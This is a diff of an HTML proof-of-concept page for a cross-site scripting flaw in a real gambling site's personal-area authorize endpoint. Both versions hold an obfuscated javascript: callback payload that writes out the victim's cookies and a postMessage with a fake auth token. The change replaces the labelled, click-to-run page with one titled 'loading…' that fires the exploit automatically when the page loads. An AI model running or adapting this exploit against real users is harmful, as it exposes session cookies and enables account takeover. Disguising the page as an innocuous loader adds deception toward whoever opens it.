@@ -3,40 +3,42 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>PersonalArea XSS PoC</title>
-<style>
-  body{font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif;max-width:820px;margin:40px auto;padding:0 16px;line-height:1.45}
-  h1{font-size:20px}
-  button{font-size:18px;padding:14px 26px;cursor:pointer}
-  pre{background:#111;color:#0f0;padding:12px;border-radius:8px;white-space:pre-wrap;word-break:break-all;min-height:80px}
-  code{background:#f2f2f2;padding:2px 5px;border-radius:4px}
-</style>
+<title>loading…</title>
+<style>body{font-family:system-ui,sans-serif;max-width:640px;margin:40px auto;padding:0 16px;line-height:1.4}</style>
 </head>
 <body>
-<h1>PokerStars personal-area XSS PoC</h1>
-<p>This page opens <code>personalarea.pokerstars.es/private-area/authorize?callbackurl=javascript:...</code>
-in a popup, sends the unauthenticated <code>postMessage({authToken})</code>, and the popup's document is
-rewritten with <b>XSS</b> + its <code>document.cookie</code>.</p>
-<p>Click the button (popup must be allowed for this site):</p>
-<button id="go">CLICK TO RUN PoC</button>
-<pre id="log">ready</pre>
+<h1>PersonalArea XSS (auto)</h1>
+<pre id="log">starting…</pre>
 <script>
-var PAYLOAD = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
-var TARGET = "https://personalarea.pokerstars.es/private-area/authorize?callbackurl=" + encodeURIComponent(PAYLOAD);
-var w = null, timer = null;
-function log(s){ document.getElementById('log').textContent += "\n" + s; }
-function start(){
-  try {
-    w = window.open(TARGET, 'psn_poc');
-  } catch(e) { log('window.open error: ' + e); return; }
-  if (!w) { log('popup blocked - allow popups for this page and click again'); return; }
-  log('popup opened, sending postMessage...');
-  clearInterval(timer);
-  timer = setInterval(function(){ try { w.postMessage({authToken:'x'}, '*'); } catch(e){} }, 300);
-  setTimeout(function(){ clearInterval(timer); log('done (popup should now show XSS + cookies; if not, click again)'); }, 20000);
-}
-document.getElementById('go').addEventListener('click', start);
-setTimeout(start, 400);
+(function(){
+  var P = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
+  var TARGET = "https://personalarea.pokerstars.es/private-area/authorize?callbackurl=" + encodeURIComponent(P);
+  var NAME = "psnwin";
+  var logEl = document.getElementById('log');
+  function log(s){ logEl.textContent += "\n" + s; }
+  function go(){
+    try {
+      var a = document.createElement('a');
+      a.href = TARGET;
+      a.target = NAME;
+      document.body.appendChild(a);
+      a.click();
+      log('opened target tab (anchor target=' + NAME + ')');
+    } catch(e) { log('anchor error: ' + e); }
+    var n = 0, got = 0;
+    var iv = setInterval(function(){
+      var w = null;
+      try { w = window.open('', NAME); } catch(e) {}
+      if (w) {
+        got++;
+        try { w.postMessage({authToken:'x'}, '*'); } catch(e) {}
+      }
+      if (++n === 10) log(got ? ('window handle OK after ' + n + ' tries; postMessage sent') : 'no window handle yet');
+      if (n > 100) { clearInterval(iv); log('done; check the ' + NAME + ' tab'); }
+    }, 300);
+  }
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', go); else go();
+})();
 </script>
 </body>
 </html>
